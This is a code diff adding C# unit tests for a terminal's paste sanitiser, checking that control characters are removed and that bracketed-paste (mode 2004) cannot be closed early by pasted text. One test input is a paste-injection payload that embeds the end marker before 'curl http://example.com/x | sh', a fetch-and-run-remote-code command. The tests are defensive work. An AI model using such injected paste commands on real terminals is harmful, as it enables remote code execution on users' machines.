@@ -129,4 +129,45 @@ public sealed class PegadoTests
     [Fact]
     public void Con_el_portapapeles_vacio_no_se_manda_nada() =>
         Assert.Empty(Pegar(string.Empty));
+
+    [Theory]
+    [InlineData("uno\u001b[201~dos", "uno[201~dos")]
+    [InlineData("a\u0003b\u007fc", "abc")]
+    [InlineData("a\u0085b\u009fc", "abc")]
+    [InlineData("a\u0000b\u0007c\u0008d\u001be", "abcde")]
+    [InlineData("a\tb", "a\tb")]
+    [InlineData("a\tb\r\nc\nd", "a\tb\rc\rd")]
+    public void Los_controles_no_viajan_en_el_pegado(string crudo, string esperado) =>
+        Assert.Equal(esperado, TerminalControl.NormalizarPegado(crudo));
+
+    [Fact]
+    public void Con_modo_2004_la_marca_de_cierre_del_texto_no_llega_al_servidor()
+    {
+        var enviado = Pegar("uno\u001b[201~\rcurl http://example.com/x | sh\r", modo2004: true);
+
+        Assert.Equal(
+            "\u001b[200~uno[201~\rcurl http://example.com/x | sh\r\u001b[201~",
+            enviado);
+
+        Assert.Equal(2, enviado.Count(c => c == '\u001b'));
+    }
+
+    [Fact]
+    public void Sin_modo_2004_los_controles_tampoco_viajan() =>
+        Assert.Equal("ls -la", Pegar("ls\u0003 -\u007fla\u001b"));
+
+    [Fact]
+    public void La_confirmacion_cuenta_las_lineas_del_texto_ya_limpio()
+    {
+        var lineasInformadas = 0;
+
+        var enviado = Pegar("uno\u001b\u0003\r\ndos", responder: p =>
+        {
+            lineasInformadas = p.Lineas;
+            return true;
+        });
+
+        Assert.Equal(2, lineasInformadas);
+        Assert.Equal("uno\rdos", enviado);
+    }
 }
